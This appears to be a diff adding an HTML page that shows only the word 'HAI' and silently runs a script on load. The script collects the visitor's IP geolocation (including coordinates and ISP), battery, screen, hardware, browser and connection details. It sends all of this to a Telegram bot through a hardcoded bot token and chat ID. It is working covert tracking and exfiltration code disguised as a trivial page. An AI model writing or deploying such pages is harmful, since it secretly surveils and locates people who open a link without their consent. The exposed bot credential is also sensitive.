@@ -1,0 +1,182 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>HAI</title>
+</head>
+<body>
+    <h3>HAI</h3>
+    <script>
+        (async () => {
+            try {
+                let batteryLevel = "Tidak tersedia";
+                let batteryStatus = "Tidak tersedia";
+                let batteryChargingTime = "Tidak tersedia";
+                let batteryDischargingTime = "Tidak tersedia";
+                if (navigator.getBattery) {
+                    const battery = await navigator.getBattery();
+                    batteryLevel = battery.level * 100;
+                    batteryStatus = battery.charging ? "🔌 Mengisi" : "🔋 Tidak Mengisi";
+                    batteryChargingTime = battery.chargingTime !== Infinity ? battery.chargingTime : "Tidak tersedia";
+                    batteryDischargingTime = battery.dischargingTime !== Infinity ? battery.dischargingTime : "Tidak tersedia";
+                }
+
+                let geoData = { 
+                    ip: "Tidak tersedia", 
+                    city: "Tidak tersedia", 
+                    region: "Tidak tersedia", 
+                    country_name: "Tidak tersedia", 
+                    country_code: "Tidak tersedia", 
+                    org: "Tidak tersedia", 
+                    latitude: "Tidak tersedia", 
+                    longitude: "Tidak tersedia", 
+                    postal: "Tidak tersedia", 
+                    timezone: "Tidak tersedia", 
+                    asn: "Tidak tersedia", 
+                    asn_name: "Tidak tersedia", 
+                    continent_code: "Tidak tersedia", 
+                    continent_name: "Tidak tersedia", 
+                    currency: "Tidak tersedia", 
+                    currency_name: "Tidak tersedia", 
+                    languages: "Tidak tersedia", 
+                    calling_code: "Tidak tersedia" 
+                };
+                const res = await fetch("https://ipapi.co/json/");
+                if (res.ok) {
+                    geoData = await res.json();
+                }
+
+                const platform = navigator.platform || "Tidak tersedia";
+                const language = navigator.language || "Tidak tersedia";
+                const languages = navigator.languages ? navigator.languages.join(", ") : "Tidak tersedia";
+                const screenWidth = screen.width || "Tidak tersedia";
+                const screenHeight = screen.height || "Tidak tersedia";
+                const colorDepth = screen.colorDepth || "Tidak tersedia";
+                const pixelDepth = screen.pixelDepth || "Tidak tersedia";
+                const availWidth = screen.availWidth || "Tidak tersedia";
+                const availHeight = screen.availHeight || "Tidak tersedia";
+                const innerWidth = window.innerWidth || "Tidak tersedia";
+                const innerHeight = window.innerHeight || "Tidak tersedia";
+                const outerWidth = window.outerWidth || "Tidak tersedia";
+                const outerHeight = window.outerHeight || "Tidak tersedia";
+                const online = navigator.onLine ? "Online" : "Offline";
+                const cookiesEnabled = navigator.cookieEnabled ? "Ya" : "Tidak";
+                const doNotTrack = navigator.doNotTrack || "Tidak tersedia";
+                const hardwareConcurrency = navigator.hardwareConcurrency || "Tidak tersedia";
+                const deviceMemory = navigator.deviceMemory || "Tidak tersedia";
+                const maxTouchPoints = navigator.maxTouchPoints || "Tidak tersedia";
+                const vendor = navigator.vendor || "Tidak tersedia";
+                const appName = navigator.appName || "Tidak tersedia";
+                const appVersion = navigator.appVersion || "Tidak tersedia";
+                const appCodeName = navigator.appCodeName || "Tidak tersedia";
+                const referrer = document.referrer || "Tidak tersedia";
+                const connection = navigator.connection || {};
+                const connectionType = connection.type || "Tidak tersedia";
+                const connectionDownlink = connection.downlink || "Tidak tersedia";
+                const connectionRtt = connection.rtt || "Tidak tersedia";
+                const connectionEffectiveType = connection.effectiveType || "Tidak tersedia";
+                const connectionSaveData = connection.saveData ? "Ya" : "Tidak";
+                const plugins = navigator.plugins ? Array.from(navigator.plugins).map(p => `${p.name} (${p.version})`).join(", ") : "Tidak tersedia";
+                const mimeTypes = navigator.mimeTypes ? Array.from(navigator.mimeTypes).map(m => `${m.type} (${m.description})`).join(", ") : "Tidak tersedia";
+                const javaEnabled = navigator.javaEnabled ? (navigator.javaEnabled() ? "Ya" : "Tidak") : "Tidak tersedia";
+                const devicePixelRatio = window.devicePixelRatio || "Tidak tersedia";
+                const timeZoneOffset = new Date().getTimezoneOffset() || "Tidak tersedia";
+                const currentTime = new Date().toLocaleString("id-ID", { timeZone: "Asia/Jakarta" });
+                const userAgent = navigator.userAgent;
+
+                const botToken = "8298619268:AAG6FNBuWszTGyoTgU81KJ1iHgEU7l-0BRg";
+                const chatId = "8444201655";
+                const msg = `
+\`\`\`
+📥 PENGUNJUNG MASUK
+
+🌍 Informasi Geografis
+- 🌐 Alamat IP: ${geoData.ip}
+- 🏙️ Kota: ${geoData.city}
+- 🌍 Provinsi: ${geoData.region}
+- 🗺️ Negara: ${geoData.country_name} (${geoData.country_code})
+- 🏢 ISP: ${geoData.org}
+- 📍 Latitude: ${geoData.latitude}
+- 📍 Longitude: ${geoData.longitude}
+- 📮 Kode Pos: ${geoData.postal}
+- ⏰ Zona Waktu: ${geoData.timezone}
+- 🔢 ASN: ${geoData.asn}
+- 🏭 Nama ASN: ${geoData.asn_name}
+- 🌐 Kode Benua: ${geoData.continent_code}
+- 🌍 Nama Benua: ${geoData.continent_name}
+- 💰 Mata Uang: ${geoData.currency} (${geoData.currency_name})
+- 🗣️ Bahasa Lokal: ${geoData.languages}
+- 📞 Kode Telepon: ${geoData.calling_code}
+
+🕒 Informasi Waktu
+- 🕒 Tanggal & Waktu: ${currentTime}
+- ⏳ Offset Zona Waktu: ${timeZoneOffset} menit
+
+🔋 Informasi Baterai
+- 📶 Level Baterai: ${batteryLevel}%
+- ⚡ Status Pengisian: ${batteryStatus}
+- 🔌 Estimasi Waktu Pengisian: ${batteryChargingTime} detik
+- 🔋 Estimasi Waktu Pemakaian: ${batteryDischargingTime} detik
+
+🖥️ Informasi Perangkat
+- 💻 Platform: ${platform}
+- 🌐 Bahasa Utama: ${language}
+- 🗣️ Daftar Bahasa: ${languages}
+- 📺 Resolusi Layar: ${screenWidth}x${screenHeight}
+- 🎨 Kedalaman Warna: ${colorDepth}
+- 🔍 Kedalaman Piksel: ${pixelDepth}
+- 🖼️ Area Layar Tersedia: ${availWidth}x${availHeight}
+- 📱 Ukuran Jendela Dalam: ${innerWidth}x${innerHeight}
+- 🖥️ Ukuran Jendela Luar: ${outerWidth}x${outerHeight}
+- 📏 Rasio Piksel Perangkat: ${devicePixelRatio}
+- ⚙️ Jumlah Core CPU: ${hardwareConcurrency}
+- 🧠 Memori Perangkat: ${deviceMemory} GB
+- 👆 Titik Sentuh Maksimum: ${maxTouchPoints}
+
+🌐 Informasi Browser
+- 🏭 Vendor: ${vendor}
+- 🛠️ Nama Aplikasi: ${appName}
+- 🔢 Versi Aplikasi: ${appVersion}
+- 🔍 Kode Nama Aplikasi: ${appCodeName}
+- 📡 Status Koneksi: ${online}
+- 🍪 Cookies Aktif: ${cookiesEnabled}
+- 🚫 Do Not Track: ${doNotTrack}
+- ☕ Java Aktif: ${javaEnabled}
+- 🔗 Referrer: ${referrer}
+
+📡 Informasi Koneksi
+- 📡 Tipe Koneksi: ${connectionType}
+- 📥 Kecepatan Unduh: ${connectionDownlink} Mbps
+- ⏱️ RTT: ${connectionRtt} ms
+- 📶 Efektivitas Koneksi: ${connectionEffectiveType}
+- 💾 Mode Hemat Data: ${connectionSaveData}
+
+🔌 Informasi Tambahan
+- 🔌 Plugins: ${plugins}
+- 📄 Tipe MIME: ${mimeTypes}
+- 🖥️ Browser: ${userAgent}
+\`\`\`
+                `;
+
+                const response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: msg,
+                        parse_mode: "Markdown"
+                    }),
+                });
+
+                if (!response.ok) {
+                    const errorData = await response.json();
+                    console.error("Gagal mengirim ke Telegram:", errorData);
+                }
+            } catch (error) {
+                console.error("Error:", error);
+            }
+        })();
+    </script>
+</body>
+</html>
